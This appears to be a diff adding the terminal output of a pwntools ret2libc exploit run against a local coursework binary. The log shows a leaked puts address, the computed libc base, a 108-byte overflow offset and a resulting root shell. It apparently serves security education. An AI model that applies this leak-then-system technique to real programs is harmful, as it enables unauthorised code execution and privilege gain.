@@ -1,0 +1,22 @@
+$ python3 src/exp/ret2libc3_exp.py
+/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/exp/ret2libc3_exp.py:56: BytesWarning: Text is not bytes; assuming UTF-8, no guarantees. See https://docs.pwntools.com/#bytes
+  io, out = leak_libc()
+[x] Starting local process '/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/ret2libc3'
+[+] Starting local process '/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/ret2libc3': pid 850
+[*] target = /mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/ret2libc3
+[*] puts@plt = 0x8049060  puts@got = 0x804c014  main = 0x8049215
+[*] offset = 0x6c (108)
+[+] puts@libc = 0xf7da1280, libc base = 0xf7d2e000
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 39B
+[x] Receiving all data: 104B
+[x] Receiving all data: 164B
+[+] Receiving all data: Done (164B)
+[*] Stopped process '/mnt/f/软件系统与安全/_exp2_work/2a_basic/src/bin/ret2libc3' (pid 850)
+uid=0(root) gid=0(root) groups=0(root)
+PWNED_RET2LIBC3
+/mnt/f/软件系统与安全/_exp2_work/2a_basic
+Welcome to ret2libc3: no system, no /bin/sh, only a leak...
+[+] ret2libc3：泄露 libc 后调用 system('/bin/sh') 拿到 shell：True
+[exit code: 0]
